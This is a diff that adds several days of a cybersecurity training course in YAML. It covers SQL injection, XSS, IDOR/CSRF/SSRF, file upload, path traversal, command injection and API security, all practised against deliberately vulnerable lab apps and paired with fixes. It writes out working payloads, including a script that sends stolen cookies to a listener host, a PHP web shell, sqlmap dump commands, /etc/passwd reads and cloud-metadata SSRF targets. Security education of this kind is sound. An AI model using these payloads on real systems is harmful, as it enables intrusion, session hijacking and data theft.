@@ -1,0 +1,507 @@
+- day: 46
+  title: SQL Injection
+  hook: SQL injection has been around for over 25 years and still breaches companies. Learn how it works, exploit it in DVWA, and fix it properly with parameterised queries.
+  level: Intermediate
+  time: 120 min
+  lab: DVWA and Burp Suite
+  goals:
+    - Explain how untrusted input changes a SQL query
+    - Recognise in-band, error-based, blind and time-based SQL injection
+    - Exploit SQL injection manually in DVWA
+    - Use sqlmap responsibly on a lab target
+    - Fix SQL injection with parameterised queries and least privilege
+  why:
+    - Still everywhere | Injection remains in the OWASP Top 10, and mass SQL injection campaigns still steal data at scale.
+    - Huge impact | One vulnerable parameter can dump an entire customer database.
+    - Easy to prevent | Parameterised queries eliminate it — a perfect developer training story.
+  concepts:
+    - type: compare
+      eyebrow: The bug
+      title: Vulnerable versus safe code
+      labels: [Vulnerable — string concatenation, Safe — parameterised query]
+      left:
+        - "query = \"SELECT * FROM users WHERE id = '\" + id + \"'\""
+        - "Input 1' OR '1'='1 returns every row"
+        - Input becomes part of the SQL code
+        - Escaping by hand misses edge cases
+      right:
+        - "cursor.execute(\"SELECT * FROM users WHERE id = %s\", (id,))"
+        - The database treats input strictly as data
+        - Works in every language and ORM
+        - Add input validation and least-privilege DB accounts
+    - type: table
+      eyebrow: Types
+      title: Types of SQL injection
+      head: [Type, How you see results, Example technique]
+      widths: [2.6, 4.4, 5.13]
+      rows:
+        - In-band (UNION) | Data appears in the page | UNION SELECT user, password FROM users
+        - Error-based | Database errors reveal data | Force a type conversion error
+        - Blind boolean | Page changes for true or false | AND SUBSTRING(version(),1,1)='8'
+        - Blind time-based | Response delay | AND SLEEP(5)
+        - Out-of-band | Data sent via DNS or HTTP | Database makes an outbound request
+        - Second-order | Stored input runs in a later query | Malicious username used in an admin report
+    - type: steps
+      eyebrow: Manual method
+      title: Exploiting a UNION-based injection
+      steps:
+        - Detect | Add a quote — does an error or change appear?
+        - Columns | ORDER BY 1, 2, 3 until it breaks
+        - Reflect | UNION SELECT 1,2 to see which columns display
+        - Enumerate | Database version, tables, columns
+        - Extract | Pull the target data — then report it
+  labs:
+    - title: Manual SQL injection in DVWA
+      goal: Set DVWA security to Low and open SQL Injection. Enter these one at a time in the User ID field.
+      shell: none
+      code: |
+        | 1'                                     → SQL error — injectable
+        | 1' OR '1'='1' -- -                     → every user returned
+        | 1' ORDER BY 3 -- -                     → error, so the query has 2 columns
+        | 1' UNION SELECT version(), database() -- -
+        | 1' UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema=database() -- -
+        | 1' UNION SELECT user, password FROM users -- -
+    - title: Automate with sqlmap — lab only
+      goal: Copy your DVWA session cookie from Burp first.
+      code: |
+        sqlmap -u "http://127.0.0.1:8080/vulnerabilities/sqli/?id=1&Submit=Submit" --cookie="PHPSESSID=abc123; security=low" --batch --dbs
+        sqlmap -u "..." --cookie="..." -D dvwa -T users --dump --batch
+        # Crack the dumped MD5 hashes from Day 43
+        hashcat -m 0 dvwa-hashes.txt /usr/share/wordlists/rockyou.txt
+    - title: Fix it — parameterised queries in Python
+      goal: Prove the payload stops working.
+      code: |
+        python3 - << 'EOF'
+        | import sqlite3
+        | db = sqlite3.connect(":memory:"); db.execute("CREATE TABLE users(id, name)")
+        | db.executemany("INSERT INTO users VALUES (?,?)", [(1,"alice"),(2,"bob")])
+        | evil = "1' OR '1'='1"
+        | print(db.execute(f"SELECT * FROM users WHERE id='{evil}'").fetchall())   # vulnerable
+        | print(db.execute("SELECT * FROM users WHERE id=?", (evil,)).fetchall())  # safe
+        | EOF
+  do:
+    - Use parameterised queries or a safe ORM everywhere
+    - Run the app’s DB account with least privilege
+    - Validate input types and lengths
+    - Log and alert on SQL errors
+  avoid:
+    - Building SQL with string concatenation
+    - Showing database errors to users
+    - Running sqlmap against sites you don’t own
+    - Relying only on a WAF to stop injection
+  cheat:
+    - "' OR '1'='1' -- - ~~ Classic authentication bypass test"
+    - ORDER BY N -- - ~~ Count query columns
+    - UNION SELECT ... -- - ~~ Pull data into the page
+    - sqlmap -u URL --dbs ~~ Enumerate databases (lab only)
+    - sqlmap ... -D DB -T TABLE --dump ~~ Dump a table (lab only)
+    - "cursor.execute(sql, params) ~~ The fix — parameterised query"
+  quiz:
+    - Why do parameterised queries stop SQL injection? | The query structure is fixed first and input is passed separately as data, so it can never become SQL code.
+    - How do you detect blind time-based SQL injection? | Inject a delay like SLEEP(5) and see whether the response is slower.
+    - Why should the app’s database account have least privilege? | So a successful injection can’t read other databases, drop tables or run OS commands.
+  challenge: Exploit SQL injection on DVWA Medium security using Burp Repeater, then write the vulnerable PHP line and its fixed version.
+  deliver: Screenshots, payloads and the code fix in days/day-046.
+
+- day: 47
+  title: Cross-Site Scripting (XSS)
+  hook: XSS lets attackers run their JavaScript in your users’ browsers — stealing sessions, faking pages and acting as the victim. Learn the three types, exploit them and shut them down with CSP.
+  level: Intermediate
+  time: 120 min
+  lab: DVWA, Juice Shop and Burp Suite
+  goals:
+    - Explain reflected, stored and DOM-based XSS
+    - Craft payloads for different contexts — HTML, attribute, JavaScript
+    - Exploit XSS in DVWA and Juice Shop
+    - Prevent XSS with output encoding, frameworks and sanitisation
+    - Deploy a Content Security Policy
+  why:
+    - Common in bug bounties | XSS is one of the most frequently reported vulnerabilities on bug bounty platforms.
+    - Runs as the victim | Anything the user can do, the attacker’s script can do — including admin actions.
+    - CSP is a strong safety net | A good Content Security Policy blocks most XSS exploitation even when a bug slips through.
+  concepts:
+    - type: cards
+      eyebrow: Types
+      title: The three kinds of XSS
+      cards:
+        - Reflected | Payload in the URL is echoed back immediately — needs the victim to click a link.
+        - Stored | Payload saved in the database — comments, profiles — hits everyone who views it.
+        - DOM-based | Client-side JavaScript writes untrusted data into the page — server never sees it.
+    - type: table
+      eyebrow: Contexts
+      title: Payloads depend on the context
+      head: [Context, Example payload, Correct defense]
+      widths: [2.8, 5.0, 4.33]
+      rows:
+        - HTML body | <script>alert(1)</script> | HTML-encode output
+        - HTML attribute | " onmouseover="alert(1) | Attribute-encode and quote attributes
+        - Image tag | <img src=x onerror=alert(1)> | HTML-encode; sanitise rich text
+        - JavaScript string | ';alert(1);// | JavaScript-encode; avoid inline scripts
+        - URL | javascript:alert(1) | Allow-list URL schemes
+    - type: compare
+      eyebrow: Defense
+      title: Preventing XSS
+      labels: [Primary defenses, Defense in depth]
+      left:
+        - Context-aware output encoding
+        - Frameworks that auto-escape — React, Angular, Jinja2
+        - Sanitise rich HTML with DOMPurify
+        - Avoid innerHTML, eval and dangerouslySetInnerHTML
+      right:
+        - Strict Content-Security-Policy with nonces
+        - HttpOnly session cookies
+        - Trusted Types in the browser
+        - WAF rules as a last layer
+  labs:
+    - title: Reflected and stored XSS in DVWA
+      goal: Security level Low. Use alert(document.domain) to prove execution.
+      shell: none
+      code: |
+        | Reflected XSS → name field:  <script>alert(document.domain)</script>
+        | Stored XSS    → message:     <img src=x onerror=alert(document.cookie)>
+        | Medium level filters <script> — try case changes or another tag:
+        |                              <svg onload=alert(1)>
+    - title: Prove the impact — steal a lab cookie
+      goal: Your own listener receives the victim’s cookie. Lab only.
+      code: |
+        # Listener on Kali
+        python3 -m http.server 9000
+        # Stored payload in DVWA (the browser sends its cookie to your listener)
+        | <script>new Image().src="http://10.10.10.4:9000/?c="+document.cookie</script>
+        > 10.10.10.5 - - "GET /?c=PHPSESSID=8f2e...;security=low HTTP/1.1" 200
+    - title: Block it with a Content Security Policy
+      goal: Serve a page with CSP and watch the browser refuse the injected script.
+      code: |
+        mkdir csp && cd csp && echo '<h1>Hi</h1><script>alert("xss")</script>' > index.html
+        python3 - << 'EOF'
+        | from http.server import SimpleHTTPRequestHandler, HTTPServer
+        | class H(SimpleHTTPRequestHandler):
+        |     def end_headers(self):
+        |         self.send_header("Content-Security-Policy", "default-src 'self'; script-src 'none'")
+        |         super().end_headers()
+        | HTTPServer(("127.0.0.1", 8090), H).serve_forever()
+        | EOF
+  do:
+    - Encode output for the exact context
+    - Use frameworks’ safe defaults
+    - Deploy a strict CSP and report violations
+    - Set HttpOnly on session cookies
+  avoid:
+    - Blacklisting script tags as your defense
+    - Inserting user input with innerHTML
+    - unsafe-inline in CSP
+    - Testing XSS on sites outside a bug bounty scope
+  cheat:
+    - <script>alert(document.domain)</script> ~~ Basic proof of execution
+    - <img src=x onerror=alert(1)> ~~ Works where script tags are filtered
+    - <svg onload=alert(1)> ~~ Short payload for tight filters
+    - "Content-Security-Policy: script-src 'self' ~~ Restrict where scripts load from"
+    - DOMPurify.sanitize(html) ~~ Safe rich-text sanitising in the browser
+  quiz:
+    - What is the difference between stored and reflected XSS? | Stored XSS is saved on the server and hits every viewer; reflected XSS comes from the request and needs the victim to click a crafted link.
+    - Why doesn’t HttpOnly fully stop XSS? | The script can still act as the user — submit forms and call APIs — even if it can’t read the cookie.
+    - What does a CSP do against XSS? | It tells the browser which script sources are allowed, blocking injected inline scripts.
+  challenge: Solve the DOM XSS and reflected XSS challenges in Juice Shop and propose a CSP that would block both.
+  deliver: Payloads, screenshots and your proposed CSP header in days/day-047.
+
+- day: 48
+  title: Broken Access Control, IDOR, CSRF and SSRF
+  hook: The number-one web risk isn’t clever injection — it’s apps that forget to check who’s asking. Learn IDOR, privilege escalation, CSRF and SSRF, and how to test them.
+  level: Intermediate
+  time: 120 min
+  lab: Juice Shop and Burp Suite
+  goals:
+    - Explain horizontal and vertical privilege escalation
+    - Find IDOR bugs by changing object identifiers
+    - Explain CSRF and how SameSite cookies and tokens stop it
+    - Explain SSRF and why cloud metadata makes it critical
+    - Test authorisation systematically with Burp
+  why:
+    - OWASP number one | Broken Access Control tops the OWASP Top 10, now including SSRF.
+    - Scanners miss it | Tools can’t know who should see what — manual testing finds these bugs.
+    - SSRF to cloud takeover | SSRF against cloud metadata services has led to major data breaches.
+  concepts:
+    - type: compare
+      eyebrow: Privilege escalation
+      title: Horizontal versus vertical
+      labels: [Horizontal — another user’s data, Vertical — higher privileges]
+      left:
+        - "GET /api/orders/1042 → change to 1043"
+        - Viewing another customer’s invoice
+        - Classic IDOR or BOLA
+        - Fix — check ownership on every object
+      right:
+        - Calling /admin/users as a normal user
+        - Setting role=admin in a request body
+        - Hidden admin buttons that still work
+        - Fix — server-side role checks on every endpoint
+    - type: cards
+      eyebrow: CSRF
+      title: Cross-site request forgery
+      cards:
+        - The attack | A malicious page makes the victim’s browser send a request to a site where they are logged in.
+        - Why it works | Browsers attach cookies automatically.
+        - Example | A hidden form on evil.com posts a password change to bank.com.
+        - SameSite cookies | Lax or Strict stop most cross-site cookie sending.
+        - Anti-CSRF tokens | Random per-session tokens the attacker can’t guess.
+        - Re-authentication | Ask for the password or MFA for sensitive actions.
+    - type: steps
+      eyebrow: SSRF
+      title: How SSRF reaches the crown jewels
+      steps:
+        - Feature | App fetches a URL for you — previews, webhooks, imports
+        - Abuse | Attacker supplies an internal URL instead
+        - Internal access | Server reaches admin panels and internal APIs
+        - Metadata | http://169.254.169.254 returns cloud credentials
+        - Takeover | Stolen keys used against cloud APIs
+  labs:
+    - title: Find an IDOR in Juice Shop
+      goal: Log in as one user, view your basket, then change the ID in Repeater.
+      code: |
+        # Your basket — note the numeric ID and your bearer token from Burp
+        curl -s http://127.0.0.1:3000/rest/basket/6 -H "Authorization: Bearer $TOKEN" | jq '.data.id'
+        # Someone else’s basket
+        curl -s http://127.0.0.1:3000/rest/basket/1 -H "Authorization: Bearer $TOKEN" | jq '.data.Products[].name'
+    - title: Build a CSRF proof of concept
+      goal: Burp Pro generates CSRF PoCs; in Community, write the HTML yourself.
+      code: |
+        cat > csrf.html << 'EOF'
+        | <form action="http://127.0.0.1:8080/vulnerabilities/csrf/" method="GET">
+        |   <input name="password_new" value="hacked"><input name="password_conf" value="hacked">
+        |   <input name="Change" value="Change">
+        | </form><script>document.forms[0].submit()</script>
+        | EOF
+        python3 -m http.server 9001
+        # Open http://127.0.0.1:9001/csrf.html while logged into DVWA (Low)
+    - title: Test SSRF safely
+      goal: Use a request-capture service to prove the server fetches URLs you control.
+      code: |
+        # Does a URL-fetch feature reach a server you control?
+        curl -s "http://lab-app/preview?url=http://10.10.10.4:9000/ssrf-test"
+        # Internal targets an attacker would try (lab only)
+        | http://127.0.0.1:22   http://localhost:6379   http://169.254.169.254/latest/meta-data/
+        # Defense check — IMDSv2 requires a token first (Day 79)
+  do:
+    - Enforce authorisation server-side on every request
+    - Use random, unguessable IDs as well as ownership checks
+    - Set SameSite cookies and use anti-CSRF tokens
+    - Allow-list destinations for any URL-fetch feature
+  avoid:
+    - Hiding admin features in the UI and calling it access control
+    - Trusting role or user ID values sent by the client
+    - Fetching arbitrary user-supplied URLs
+    - Leaving IMDSv1 enabled on cloud instances
+  cheat:
+    - Burp Repeater — change IDs ~~ Manual IDOR testing
+    - Autorize extension ~~ Replays requests as a low-privilege user
+    - SameSite=Lax; Secure; HttpOnly ~~ Safer session cookie flags
+    - 169.254.169.254 ~~ Cloud metadata — the classic SSRF target
+    - interactsh / Burp Collaborator ~~ Catch out-of-band SSRF callbacks
+  quiz:
+    - What is an IDOR? | An insecure direct object reference — accessing another user’s object by changing its identifier, with no ownership check.
+    - Why do SameSite cookies stop most CSRF? | The browser doesn’t send them on cross-site requests, so the forged request isn’t authenticated.
+    - Why is SSRF so dangerous in the cloud? | It can reach the metadata service and steal temporary credentials for the cloud account.
+  challenge: Find three access control bugs in Juice Shop — one horizontal, one vertical and one of your choice — and write proper bug reports.
+  deliver: Three bug reports with steps, impact and fix in days/day-048.
+
+- day: 49
+  title: File Upload, Path Traversal and Command Injection
+  hook: Three bugs that often lead straight to a shell on the server. Learn how they work in DVWA, how attackers chain them and how developers prevent them.
+  level: Intermediate
+  time: 120 min
+  lab: DVWA and Burp Suite
+  goals:
+    - Exploit OS command injection and understand shell metacharacters
+    - Exploit path traversal and local file inclusion
+    - Bypass weak file upload filters in the lab
+    - Chain an upload with execution to gain a web shell
+    - Apply the correct fix for each bug class
+  why:
+    - Remote code execution | These bugs often give attackers full control of the server.
+    - Edge devices are full of them | Many mass-exploited firewall and VPN bugs are command injection or path traversal.
+    - Simple fixes exist | Avoid shells, canonicalise paths and validate uploads properly.
+  concepts:
+    - type: cards
+      eyebrow: Command injection
+      title: How command injection works
+      cards:
+        - The bug | User input is passed into a shell command — ping $ip.
+        - Metacharacters | ; && || | and backticks chain extra commands.
+        - Blind variants | No output? Use sleep or an outbound callback.
+        - Fix | Avoid the shell — call programs with argument arrays.
+        - Validate | Allow-list formats — an IP must look like an IP.
+        - Least privilege | Run the web app as a low-privilege user.
+    - type: compare
+      eyebrow: Path traversal
+      title: Path traversal and file inclusion
+      labels: [Attack, Fix]
+      left:
+        - ../../../../etc/passwd climbs out of the web folder
+        - Encoding tricks such as %2e%2e%2f and ..%252f
+        - LFI includes local files as code
+        - Log poisoning can turn LFI into code execution
+      right:
+        - Never build paths from raw user input
+        - Map IDs to files server-side
+        - Canonicalise, then check the path stays in the base folder
+        - Disable remote includes in PHP
+    - type: table
+      eyebrow: File upload
+      title: Weak upload checks and real defenses
+      head: [Weak check, Bypass, Real defense]
+      widths: [3.4, 4.3, 4.43]
+      rows:
+        - Extension blacklist | .php5, .phtml, shell.php.jpg | Allow-list extensions
+        - Content-Type header | Change it in Burp | Check file content (magic bytes)
+        - Client-side JavaScript | Bypass with a proxy | Validate on the server
+        - Same-folder storage | Uploaded file executes | Store outside web root, random names
+        - No size limit | Denial of service | Limit size and scan with antivirus
+  labs:
+    - title: Command injection in DVWA
+      goal: Security Low, Command Injection page. Enter these in the IP field.
+      shell: none
+      code: |
+        | 127.0.0.1; id                  → uid=33(www-data)
+        | 127.0.0.1 && cat /etc/passwd
+        | 127.0.0.1 | uname -a
+        | Medium blocks ; and && — try:  127.0.0.1 | whoami
+        | Blind test:                    127.0.0.1; sleep 5
+    - title: Path traversal and LFI in DVWA
+      goal: File Inclusion page — change the page parameter.
+      code: |
+        curl -s -b "PHPSESSID=$SID; security=low" "http://127.0.0.1:8080/vulnerabilities/fi/?page=../../../../../etc/passwd" | head -5
+        # PHP filter wrapper reads source code as base64
+        curl -s -b "PHPSESSID=$SID; security=low" "http://127.0.0.1:8080/vulnerabilities/fi/?page=php://filter/convert.base64-encode/resource=index.php" | grep -oE '[A-Za-z0-9+/=]{100,}' | base64 -d | head
+    - title: Upload a web shell — lab only
+      goal: DVWA File Upload, security Low. A tiny PHP shell proves code execution.
+      code: |
+        echo '<?php system($_GET["c"]); ?>' > shell.php
+        # Upload shell.php through the DVWA form, then:
+        curl -s "http://127.0.0.1:8080/hackable/uploads/shell.php?c=id"
+        > uid=33(www-data) gid=33(www-data) groups=33(www-data)
+        # Defender view — find web shells
+        find /var/www -name "*.php" -newer /var/www/html/index.php
+  do:
+    - Use safe APIs instead of shell commands
+    - Allow-list file types, check magic bytes and rename uploads
+    - Store uploads outside the web root
+    - Run web servers as unprivileged users
+  avoid:
+    - Passing user input to system, exec or eval
+    - Trusting file extensions or Content-Type
+    - Building file paths from user input
+    - Leaving uploaded files executable
+  cheat:
+    - ; && || | `cmd` $(cmd) ~~ Shell metacharacters for chaining
+    - ../../../../etc/passwd ~~ Classic traversal test
+    - php://filter/convert.base64-encode/resource=FILE ~~ Read PHP source via LFI
+    - "subprocess.run(['ping','-c','1',ip]) ~~ Safe command call in Python — no shell"
+    - find /var/www -newer REF -name "*.php" ~~ Hunt for new web shells
+  quiz:
+    - Why is subprocess.run with a list safer than os.system? | No shell parses the input, so metacharacters can’t chain extra commands.
+    - What makes an upload filter that checks only Content-Type weak? | The client controls that header and can change it in a proxy.
+    - How do you safely serve user-chosen files? | Map an ID to a file server-side, or canonicalise the path and verify it stays inside the base directory.
+  challenge: Chain DVWA bugs at Medium security — upload or include your code, get command execution, and write how each control should have stopped you.
+  deliver: An attack chain write-up with fixes in days/day-049.
+
+- day: 50
+  title: API Security
+  hook: Modern apps are mostly APIs, and attackers know it. Learn the OWASP API Security Top 10, test REST and GraphQL endpoints, and find the bugs scanners miss.
+  level: Intermediate
+  time: 120 min
+  lab: crAPI or VAmPI in Docker, Postman or Burp
+  goals:
+    - Explain the OWASP API Security Top 10 (2023)
+    - Discover undocumented endpoints and API versions
+    - Test for BOLA, broken authentication and mass assignment
+    - Probe GraphQL with introspection
+    - Recommend API gateway and design controls
+  why:
+    - APIs carry the data | Mobile apps, SPAs and partners all talk to APIs — that’s where the data is.
+    - Business logic bugs | Most API flaws are authorisation and logic problems that scanners can’t see.
+    - Shadow APIs | Forgotten old versions and undocumented endpoints are frequent breach paths.
+  concepts:
+    - type: table
+      eyebrow: The list
+      title: OWASP API Security Top 10 — 2023
+      head: [ID, Risk, One-line example]
+      widths: [1.6, 5.0, 5.53]
+      rows:
+        - API1 | Broken Object Level Authorization | /api/users/12/orders returns user 13’s orders
+        - API2 | Broken Authentication | Weak tokens, no rate limit on login
+        - API3 | Broken Object Property Level Authorization | Mass assignment or excessive data in responses
+        - API4 | Unrestricted Resource Consumption | No limits — huge page sizes, costly SMS sends
+        - API5 | Broken Function Level Authorization | Regular user calls admin functions
+        - API6 | Unrestricted Access to Sensitive Business Flows | Bots buy all the stock or abuse referrals
+        - API7 | Server-Side Request Forgery | Webhook URL reaches internal services
+        - API8 | Security Misconfiguration | Verbose errors, permissive CORS
+        - API9 | Improper Inventory Management | Old /v1 still live without fixes
+        - API10 | Unsafe Consumption of APIs | Trusting third-party API data blindly
+    - type: cards
+      eyebrow: Testing
+      title: An API testing checklist
+      cards:
+        - Find the docs | /swagger.json, /openapi.yaml, /api-docs, /graphql.
+        - Map versions | Try /v1, /v2, /internal and /beta paths.
+        - Swap IDs | Every ID in a path or body — can you reach others’ data?
+        - Add fields | Send role, isAdmin or price in JSON — mass assignment.
+        - Strip auth | Remove or replay tokens; try other users’ tokens.
+        - Hammer it | Rate limits on login, OTP and expensive calls.
+    - type: compare
+      eyebrow: GraphQL
+      title: GraphQL-specific risks
+      labels: [Risk, Control]
+      left:
+        - Introspection reveals the whole schema
+        - Deeply nested queries cause denial of service
+        - Batching bypasses rate limits on login
+        - Field-level authorisation often missing
+      right:
+        - Disable introspection in production
+        - Query depth and cost limits
+        - Limit batch sizes and rate-limit per operation
+        - Authorise in resolvers, not just at the gateway
+  labs:
+    - title: Run a vulnerable API
+      goal: VAmPI is a small vulnerable REST API built for practice.
+      code: |
+        docker run -d --name vampi -p 127.0.0.1:5000:5000 erev0s/vampi:latest
+        curl -s http://127.0.0.1:5000/createdb
+        curl -s http://127.0.0.1:5000/openapi.json | jq '.paths | keys'
+        # Register and log in to get a token
+        curl -s -X POST http://127.0.0.1:5000/users/v1/register -H "Content-Type: application/json" -d '{"username":"tester","password":"pass1234","email":"t@lab.local"}'
+    - title: Find data exposure and mass assignment
+      goal: Look for fields that should never be returned or accepted.
+      code: |
+        # Excessive data exposure — debug endpoint
+        curl -s http://127.0.0.1:5000/users/v1/_debug | jq '.users[0]'
+        # Mass assignment — try to register as an admin
+        curl -s -X POST http://127.0.0.1:5000/users/v1/register -H "Content-Type: application/json" -d '{"username":"evil","password":"pass1234","email":"e@lab.local","admin":true}'
+        curl -s http://127.0.0.1:5000/users/v1/evil | jq
+    - title: Probe GraphQL introspection
+      goal: Against a lab GraphQL target such as DVGA.
+      code: |
+        docker run -d --name dvga -p 127.0.0.1:5013:5013 -e WEB_HOST=0.0.0.0 dolevf/dvga
+        curl -s http://127.0.0.1:5013/graphql -H "Content-Type: application/json" -d '{"query":"{__schema{types{name}}}"}' | jq '.data.__schema.types[].name' | head
+  do:
+    - Keep a full inventory of APIs and versions
+    - Authorise every object and every field
+    - Use allow-listed request schemas to block mass assignment
+    - Rate-limit by user, IP and operation
+  avoid:
+    - Returning whole database objects and filtering in the front end
+    - Leaving old API versions live
+    - Relying on the gateway alone for authorisation
+    - Exposing debug endpoints and introspection in production
+  cheat:
+    - curl -s URL/openapi.json | jq '.paths' ~~ List documented endpoints
+    - ffuf -u URL/api/FUZZ -w api-words.txt ~~ Discover hidden API routes
+    - jq ~~ Read and filter JSON responses
+    - "{__schema{types{name}}} ~~ GraphQL introspection query"
+    - Postman / Bruno / Burp ~~ Build and replay API requests
+  quiz:
+    - What is BOLA? | Broken Object Level Authorization — the API returns objects without checking the caller owns them.
+    - What is mass assignment? | Binding all client-supplied fields to an object, letting attackers set fields like isAdmin.
+    - Why are old API versions risky? | They often lack newer security fixes but still reach the same data.
+  challenge: Find and document at least five OWASP API Top 10 issues in VAmPI, each mapped to its API ID with a fix.
+  deliver: An API security report in days/day-050. Phase 4 complete — you are halfway there!
